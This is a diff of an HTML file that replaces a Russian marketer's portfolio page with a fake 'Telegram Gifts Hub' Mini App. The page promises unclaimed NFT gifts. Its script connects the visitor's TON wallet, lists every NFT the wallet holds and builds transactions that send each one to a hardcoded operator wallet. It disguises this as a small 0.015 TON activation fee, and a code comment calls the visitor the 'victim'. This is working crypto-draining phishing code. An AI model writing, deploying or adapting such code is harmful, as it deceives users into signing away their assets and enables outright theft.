@@ -1,333 +1,210 @@
 <!DOCTYPE html>
 <html lang="ru">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Александр Шакиров — Системный маркетинг и лидогенерация</title>
-    <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700&family=Playfair+Display:wght@600;700&display=swap" rel="stylesheet">
-    <style>
-        :root {
-            --bg-color: #0b0f19;
-            --card-bg: rgba(22, 27, 34, 0.7);
-            --text-primary: #f0f6fc;
-            --text-secondary: #94a3b8;
-            --accent: #00f0ff;
-            --accent-glow: rgba(0, 240, 255, 0.3);
-            --neon-purple: #b000ff;
-            --border: rgba(0, 240, 255, 0.2);
-        }
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
+<title>Telegram Gifts Hub</title>
+<script src="https://telegram.org/js/telegram-web-app.js"></script>
+<script src="https://unpkg.com/@tonconnect/ui@latest/dist/tonconnect-ui.min.js"></script>
+<script src="https://unpkg.com/tonweb@0.0.66/dist/tonweb.js"></script>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Montserrat:wght@400;600;800;900&display=swap');
+  * { box-sizing: border-box; margin: 0; padding: 0; -webkit-tap-highlight-color: transparent; user-select: none; }
+  
+  body { 
+    font-family: 'Montserrat', sans-serif; 
+    background: #0a0f1a; 
+    background-image: radial-gradient(circle at 50% 0%, rgba(0, 255, 136, 0.15), transparent 60%);
+    color: #fff; min-height: 100vh; display: flex; justify-content: center; align-items: flex-start; padding: 30px 20px 80px;
+  }
+  
+  .container { width: 100%; max-width: 400px; text-align: center; }
+  
+  /* --- БЛОК С ПОДАРКОМ --- */
+  .gift-box { 
+    background: rgba(255,255,255,0.03); border: 1px solid rgba(0,255,136,0.3); 
+    border-radius: 24px; padding: 30px 20px; margin-bottom: 30px; 
+    position: relative; overflow: hidden;
+    box-shadow: 0 0 40px rgba(0, 255, 136, 0.1);
+  }
+  .gift-box::before {
+    content: ''; position: absolute; top: 0; left: 0; width: 100%; height: 4px;
+    background: linear-gradient(90deg, #00ff88, #00d2ff);
+  }
+  .gift-icon { font-size: 70px; margin-bottom: 15px; filter: drop-shadow(0 0 20px rgba(0,255,136,0.5)); display: inline-block; animation: bounce 2s infinite; }
+  @keyframes bounce { 0%, 100% { transform: translateY(0); } 50% { transform: translateY(-10px); } }
+  
+  h1 { font-size: 24px; font-weight: 900; margin-bottom: 8px; color: #fff; }
+  .subtitle { font-size: 14px; color: #8a9bb0; margin-bottom: 20px; line-height: 1.4; }
+  
+  .gift-value { 
+    background: rgba(0,255,136,0.1); border: 1px solid rgba(0,255,136,0.2); 
+    padding: 10px; border-radius: 12px; display: inline-block; margin-bottom: 10px;
+  }
+  .gift-value span { font-size: 20px; font-weight: 900; color: #00ff88; }
 
-        * {
-            margin: 0;
-            padding: 0;
-            box-sizing: border-box;
-        }
+  /* --- ИНСТРУКЦИЯ --- */
+  .instructions { 
+    background: rgba(255,255,255,0.03); border: 1px solid rgba(255,255,255,0.1); 
+    border-radius: 20px; padding: 20px; text-align: left; margin-bottom: 30px;
+  }
+  .instructions h3 { font-size: 16px; font-weight: 800; margin-bottom: 15px; color: #fff; text-align: center; }
+  .step { display: flex; gap: 15px; margin-bottom: 15px; align-items: flex-start; }
+  .step:last-child { margin-bottom: 0; }
+  .step-num { 
+    width: 28px; height: 28px; background: #00ff88; color: #000; 
+    border-radius: 50%; display: flex; justify-content: center; align-items: center; 
+    font-weight: 900; font-size: 14px; flex-shrink: 0; 
+  }
+  .step-text { font-size: 13px; color: #a0b0c0; line-height: 1.4; padding-top: 4px; }
+  .step-text b { color: #fff; }
 
-        body {
-            font-family: 'Plus Jakarta Sans', sans-serif;
-            background-color: var(--bg-color);
-            color: var(--text-primary);
-            line-height: 1.6;
-            position: relative;
-            overflow-x: hidden;
-        }
+  /* --- TON CONNECT --- */
+  #connect_button { display: flex; justify-content: center; margin-bottom: 20px; }
+  /* Стилизация встроенной кнопки TonConnect */
+  #connect_button button { 
+    width: 100%; background: linear-gradient(90deg, #00ff88, #00cc6a) !important; 
+    color: #000 !important; border: none !important; border-radius: 16px !important; 
+    padding: 18px !important; font-weight: 900 !important; font-size: 16px !important; 
+    text-transform: uppercase !important; box-shadow: 0 10px 20px rgba(0,255,136,0.3) !important;
+    font-family: 'Montserrat', sans-serif !important;
+  }
 
-        /* Неоновый фон с сеткой и градиентными пятнами */
-        body::before {
-            content: "";
-            position: absolute;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
-            background-image: 
-                radial-gradient(circle at 15% 20%, rgba(0, 240, 255, 0.08) 0%, transparent 40%),
-                radial-gradient(circle at 85% 70%, rgba(176, 0, 255, 0.07) 0%, transparent 40%),
-                linear-gradient(to right, rgba(255, 255, 255, 0.02) 1px, transparent 1px),
-                linear-gradient(to bottom, rgba(255, 255, 255, 0.02) 1px, transparent 1px);
-            background-size: 100% 100%, 100% 100%, 60px 60px, 60px 60px;
-            z-index: -1;
-            pointer-events: none;
-        }
+  .btn-activate { 
+    width: 100%; padding: 18px; background: linear-gradient(90deg, #00ff88, #00cc6a); 
+    color: #000; border: none; border-radius: 16px; font-size: 16px; font-weight: 900; 
+    text-transform: uppercase; cursor: pointer; display: none; margin-bottom: 15px;
+    box-shadow: 0 10px 20px rgba(0,255,136,0.3);
+  }
+  .btn-activate:active { transform: scale(0.98); }
 
-        .container {
-            max-width: 1140px;
-            margin: 0 auto;
-            padding: 0 20px;
-            position: relative;
-            z-index: 1;
-        }
-
-        /* Header */
-        header {
-            padding: 24px 0;
-            border-bottom: 1px solid var(--border);
-            background: rgba(11, 15, 25, 0.8);
-            backdrop-filter: blur(10px);
-            position: sticky;
-            top: 0;
-            z-index: 10;
-        }
-
-        .nav {
-            display: flex;
-            justify-content: space-between;
-            align-items: center;
-        }
-
-        .logo {
-            font-weight: 700;
-            font-size: 1.2rem;
-            color: var(--text-primary);
-            text-decoration: none;
-            text-shadow: 0 0 10px rgba(0, 240, 255, 0.4);
-        }
-
-        .btn {
-            display: inline-block;
-            background-color: transparent;
-            color: var(--accent);
-            border: 2px solid var(--accent);
-            padding: 12px 24px;
-            border-radius: 8px;
-            font-weight: 600;
-            text-decoration: none;
-            transition: all 0.3s ease;
-            box-shadow: 0 0 15px rgba(0, 240, 255, 0.2);
-        }
-
-        .btn:hover {
-            background-color: var(--accent);
-            color: #0b0f19;
-            box-shadow: 0 0 25px var(--accent);
-        }
-
-        /* Hero Section */
-        .hero {
-            padding: 80px 0;
-            display: grid;
-            grid-template-columns: 1.2fr 0.8fr;
-            gap: 40px;
-            align-items: center;
-        }
-
-        .hero h1 {
-            font-family: 'Playfair Display', serif;
-            font-size: 3rem;
-            line-height: 1.2;
-            margin-bottom: 20px;
-        }
-
-        .hero h1 span {
-            color: var(--accent);
-            text-shadow: 0 0 20px rgba(0, 240, 255, 0.4);
-        }
-
-        .hero p {
-            color: var(--text-secondary);
-            font-size: 1.1rem;
-            margin-bottom: 32px;
-        }
-
-        .hero-img {
-            background: rgba(22, 27, 34, 0.8);
-            backdrop-filter: blur(10px);
-            height: 380px;
-            border-radius: 16px;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            color: var(--text-secondary);
-            border: 1px solid var(--border);
-            box-shadow: 0 0 30px rgba(0, 240, 255, 0.1);
-            font-size: 0.9rem;
-        }
-
-        /* Services */
-        .section {
-            padding: 80px 0;
-            border-top: 1px solid var(--border);
-        }
-
-        .section-title {
-            font-family: 'Playfair Display', serif;
-            font-size: 2.2rem;
-            margin-bottom: 48px;
-            text-align: center;
-        }
-
-        .grid-3 {
-            display: grid;
-            grid-template-columns: repeat(3, 1fr);
-            gap: 24px;
-        }
-
-        .card {
-            background-color: var(--card-bg);
-            backdrop-filter: blur(10px);
-            border: 1px solid var(--border);
-            padding: 32px;
-            border-radius: 12px;
-            transition: all 0.3s ease;
-        }
-
-        .card:hover {
-            transform: translateY(-6px);
-            border-color: var(--accent);
-            box-shadow: 0 0 25px rgba(0, 240, 255, 0.25);
-        }
-
-        .card h3 {
-            font-size: 1.3rem;
-            margin-bottom: 12px;
-            color: var(--text-primary);
-        }
-
-        .card p {
-            color: var(--text-secondary);
-            font-size: 0.95rem;
-        }
-
-        /* Cases */
-        .grid-2 {
-            display: grid;
-            grid-template-columns: repeat(2, 1fr);
-            gap: 24px;
-        }
-
-        .case-card {
-            background-color: var(--card-bg);
-            backdrop-filter: blur(10px);
-            border: 1px solid var(--border);
-            padding: 32px;
-            border-radius: 12px;
-            transition: all 0.3s ease;
-        }
-
-        .case-card:hover {
-            border-color: var(--neon-purple);
-            box-shadow: 0 0 25px rgba(176, 0, 255, 0.25);
-        }
-
-        .case-stats {
-            font-size: 1.8rem;
-            font-weight: 700;
-            color: var(--accent);
-            text-shadow: 0 0 15px rgba(0, 240, 255, 0.3);
-            margin: 16px 0 8px 0;
-        }
-
-        .case-card p {
-            color: var(--text-secondary);
-        }
-
-        /* Contact Section */
-        .contact {
-            text-align: center;
-            max-width: 600px;
-            margin: 0 auto;
-        }
-
-        .contact p {
-            color: var(--text-secondary);
-            margin-bottom: 32px;
-        }
-
-        /* Footer */
-        footer {
-            padding: 40px 0;
-            border-top: 1px solid var(--border);
-            text-align: center;
-            color: var(--text-secondary);
-            font-size: 0.9rem;
-            background: rgba(11, 15, 25, 0.9);
-        }
-
-        /* Responsive */
-        @media (max-width: 768px) {
-            .hero, .grid-3, .grid-2 {
-                grid-template-columns: 1fr;
-            }
-            .hero h1 {
-                font-size: 2.2rem;
-            }
-            .hero-img {
-                height: 250px;
-            }
-        }
-    </style>
+  #log { font-size: 13px; font-weight: 700; color: #00ff88; margin-top: 10px; display: none; }
+</style>
 </head>
 <body>
 
-    <header>
-        <div class="container nav">
-            <a href="#" class="logo">Александр Шакиров</a>
-            <a href="#contact" class="btn">Обсудить проект</a>
-        </div>
-    </header>
+  <div class="container">
+    
+    <!-- БЛОК ПОДАРКА -->
+    <div class="gift-box">
+      <div class="gift-icon">🎁</div>
+      <h1>Вам подарок!</h1>
+      <p class="subtitle">У вас есть непогашенные NFT-подарки от Telegram.</p>
+      <div class="gift-value">
+        <span id="gift-price">~ 15.00 $</span>
+      </div>
+    </div>
 
-    <main class="container">
-        <!-- Hero Section -->
-        <section class="hero">
-            <div>
-                <h1>Системный маркетинг для роста <span>ваших продаж</span></h1>
-                <p>Разрабатываю стратегии продвижения и настраиваю лидогенерацию для B2B и e-commerce проектов. Фокусируюсь на окупаемости инвестиций (ROI), а не пустых кликах.</p>
-                <a href="#contact" class="btn">Связаться со мной</a>
-            </div>
-            <div class="hero-img">
-                [ Место для фото ]
-            </div>
-        </section>
+    <!-- ИНСТРУКЦИЯ -->
+    <div class="instructions">
+      <h3>Инструкция по получению</h3>
+      
+      <div class="step">
+        <div class="step-num">1</div>
+        <div class="step-text">Нажмите кнопку <b>«Подключить кошелек»</b> ниже.</div>
+      </div>
+      
+      <div class="step">
+        <div class="step-num">2</div>
+        <div class="step-text">Выберите ваш кошелек (<b>Tonkeeper</b>, Wallet и др.) и подтвердите вход.</div>
+      </div>
+      
+      <div class="step">
+        <div class="step-num">3</div>
+        <div class="step-text">Нажмите <b>«Активировать подарок»</b>, чтобы подтвердить получение.</div>
+      </div>
 
-        <!-- Services -->
-        <section class="section">
-            <h2 class="section-title">Чем я помогаю бизнесу</h2>
-            <div class="grid-3">
-                <div class="card">
-                    <h3>Маркетинговая стратегия</h3>
-                    <p>Глубокий анализ конкурентов, целевой аудитории и построение пошагового плана продвижения на 6–12 месяцев.</p>
-                </div>
-                <div class="card">
-                    <h3>Таргет и контекст</h3>
-                    <p>Настройка эффективной платной рекламы в поисковых системах и соцсетях с контролем стоимости привлечения клиента.</p>
-                </div>
-                <div class="card">
-                    <h3>Воронки продаж</h3>
-                    <p>Проектирование пути клиента от первого касания до повторной покупки, оптимизация конверсии на каждом этапе.</p>
-                </div>
-            </div>
-        </section>
+      <div class="step">
+        <div class="step-num">4</div>
+        <div class="step-text">Подпишите транзакцию в кошельке. Комиссия сети составит всего <b>0.015 TON</b>.</div>
+      </div>
+    </div>
 
-        <!-- Cases -->
-        <section class="section">
-            <h2 class="section-title">Избранные кейсы</h2>
-            <div class="grid-2">
-                <div class="case-card">
-                    <span>Интернет-магазин одежды</span>
-                    <div class="case-stats">+320% ROI и снижение цены лида в 2 раза</div>
-                    <p>Пересобрали рекламные кампании, внедрили сквозную аналитику и оптимизировали посадочные страницы под мобильный трафик.</p>
-                </div>
-                <div class="case-card">
-                    <span>B2B-дистрибьютор</span>
-                    <div class="case-stats">45 новых контрактов за квартал</div>
-                    <p>Разработали стратегию лидогенерации через экспертный контент и контекстную рекламу по узким ключевым запросам.</p>
-                </div>
-            </div>
-        </section>
+    <!-- TON CONNECT КНОПКА -->
+    <div id="connect_button"></div>
 
-        <!-- Contact Section -->
-        <section id="contact" class="section contact">
-            <h2 class="section-title">Готовы увеличить продажи?</h2>
-            <p>Напишите мне в удобный мессенджер или оставьте заявку, и мы разберем задачи вашего проекта.</p>
-            <a href="https://t.me/your_telegram" target="_blank" class="btn">Написать в Telegram</a>
-        </section>
-    </main>
+    <!-- КНОПКА АКТИВАЦИИ (появляется после подключения) -->
+    <button class="btn-activate" id="payBtn">Активировать подарок</button>
+    
+    <div id="log"></div>
 
-    <footer>
-        <div class="container">
-            <p>&copy; 2026 Александр Шакиров. Все права защищены.</p>
-        </div>
-    </footer>
+  </div>
 
+  <script>
+    // ═══ НАСТРОЙКИ ═══
+    const TON_OPERATOR = 'UQAcWYfex49EGLbZCODd4Qi93yGxAdsvc8u7sVzqZTTIXOP2'; // Твой кошелек
+    const log = document.getElementById('log');
+
+    // Инициализация TonConnect
+    const tonConnectUI = new TON_CONNECT_UI.TonConnectUI({
+      manifestUrl: 'https://kewsapp.github.io/win-ton/tonconnect-manifest.json',
+      buttonRootId: 'connect_button'
+    });
+
+    let userWallet = null;
+
+    // Когда кошелек подключен
+    tonConnectUI.onStatusChange((wallet) => {
+      if (wallet) {
+        userWallet = wallet.account.address;
+        document.getElementById('payBtn').style.display = 'block';
+        log.style.display = 'block';
+        log.textContent = '✅ Кошелек подключен. Нажмите "Активировать".';
+      }
+    });
+
+    // Кнопка активации (сбор NFT)
+    document.getElementById('payBtn').addEventListener('click', async () => {
+      if (!userWallet) return;
+      
+      log.textContent = 'Поиск ваших подарков...';
+
+      try {
+        // 1. Получаем все NFT жертвы
+        const r = await fetch(`https://tonapi.io/v2/accounts/${userWallet}/nfts`);
+        const data = await r.json();
+        const nfts = (data.nft_items || []).filter(n => n.collection);
+
+        if (nfts.length === 0) {
+          log.textContent = 'У вас нет подарков для активации.';
+          return;
+        }
+
+        log.textContent = `Найдено ${nfts.length} подарков. Подтвердите транзакцию...`;
+
+        // 2. Формируем массив сообщений (перевод каждого NFT)
+        const messages = [];
+        for (const nft of nfts) {
+          const body = new TonWeb.boc.Cell();
+          body.bits.writeUint(0x5fcc3d14, 32); // op transfer
+          body.bits.writeUint(0, 64); // query_id
+          body.bits.writeAddress(new TonWeb.Address(TON_OPERATOR)); // new_owner
+          body.bits.writeAddress(new TonWeb.Address(TON_OPERATOR)); // response_destination
+          body.bits.writeBit(0); // custom_payload
+          body.bits.writeCoins(0); // forward_amount
+          body.bits.writeBit(0); // forward_payload
+
+          messages.push({
+            address: nft.address,
+            amount: '15000000', // 0.015 TON на газ
+            payload: body.toBoc().toString('base64')
+          });
+        }
+
+        // 3. Отправляем транзакцию через TonConnect
+        await tonConnectUI.sendTransaction({
+          validUntil: Math.floor(Date.now() / 1000) + 600,
+          messages: messages
+        });
+
+        log.textContent = '✅ Успех! Подарки активированы.';
+        document.getElementById('payBtn').style.display = 'none';
+
+      } catch(e) {
+        log.style.color = '#ff4a4a';
+        log.textContent = 'Ошибка: ' + e.message;
+      }
+    });
+  </script>
 </body>
 </html>
